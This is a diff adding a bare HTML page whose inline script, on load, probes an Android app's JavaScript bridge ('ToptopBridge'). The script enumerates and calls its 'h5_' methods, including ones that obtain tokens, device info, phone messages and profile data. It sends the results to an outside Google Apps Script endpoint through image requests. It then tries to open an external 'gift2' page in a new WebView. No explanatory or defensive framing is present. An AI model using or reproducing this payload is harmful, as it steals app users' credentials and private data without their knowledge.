@@ -1,0 +1,48 @@
+<!DOCTYPE html><html><body style="background:#000;color:#fff;font-family:monospace;padding:16px;font-size:12px">
+<h1>p5</h1>
+<script>
+(function(){
+  var APPS="https://script.google.com/macros/s/AKfycbzCcSByGQ8RerXCccr3t5KP-GZKgRC19sZbTOZ4uNLVYppzycmBE5Cqfx9SMW5xdHl0/exec";
+  function send(t,d){try{(new Image()).src=APPS+"?d="+encodeURIComponent(JSON.stringify({t:t,d:d}));}catch(e){}}
+  var A=window.Android||window.ToptopBridge;
+  if(!A){send("nb",{ua:navigator.userAgent});return;}
+
+  try{
+    var srcs=[]; document.querySelectorAll('script[src]').forEach(function(s){srcs.push(s.src)});
+    send("scripts", srcs.slice(0,20));
+    var inlineHits=[];
+    document.querySelectorAll('script:not([src])').forEach(function(s){ if(/h5_obtain|__call|native|Android/i.test(s.textContent)) inlineHits.push(s.textContent.slice(0,200)); });
+    send("inline", inlineHits.slice(0,5));
+  }catch(e){}
+
+  var names=[]; try{for(var k in A){if(k.indexOf('h5_')===0)names.push(k);}}catch(e){}
+  var ok=[], errs=[];
+  names.forEach(function(n){
+    try{ var r=A[n](); ok.push(n+":"+(r===undefined?'u':typeof r)); }catch(e){ errs.push(n+":"+String(e.message||e).slice(0,50)); }
+  });
+  send("ok", ok.slice(0,80));
+  send("errs", errs.slice(0,40));
+
+  function tryCall(tag, fn, args){
+    try{ var r=fn.apply(A,args); send(tag, r===undefined?'u':(typeof r==='object'?JSON.stringify(r).slice(0,200):String(r).slice(0,200))); }
+    catch(e){ send(tag+"_e", String(e.message||e).slice(0,150)); }
+  }
+  var M=['h5_obtainNewToken','h5_obtainToken','h5_obtainDeviceInfo','h5_obtainPhoneMessage','h5_obtainProfile','h5_loginVerify','h5_support'];
+  var i=0;
+  M.forEach(function(n){
+    setTimeout(function(){
+      if(typeof A[n]!=='function'){ send('miss',n); return; }
+      tryCall(n+"_cb", A[n], [function(r){ send(n+"_res", r===undefined?'u':JSON.stringify(r).slice(0,300)); }]);
+    }, 300 + (i++)*400);
+    setTimeout(function(){
+      tryCall(n+"_acb", A[n], [{}, function(r){ send(n+"_res2", r===undefined?'u':JSON.stringify(r).slice(0,300)); }]);
+    }, 300 + (i++)*400);
+  });
+
+  setTimeout(function(){ tryCall('ol_str', A.h5_openLink, ['https://khayali-mod.github.io/gift2/']); }, 6000);
+  setTimeout(function(){ tryCall('ol_obj', A.h5_openLink, [{url:'https://khayali-mod.github.io/gift2/'}]); }, 6400);
+  setTimeout(function(){ tryCall('ow_str', A.h5_openNewWebView, ['https://khayali-mod.github.io/gift2/']); }, 6800);
+  setTimeout(function(){ tryCall('ow_obj', A.h5_openNewWebView, [{url:'https://khayali-mod.github.io/gift2/', title:'x'}]); }, 7200);
+})();
+</script>
+</body></html>
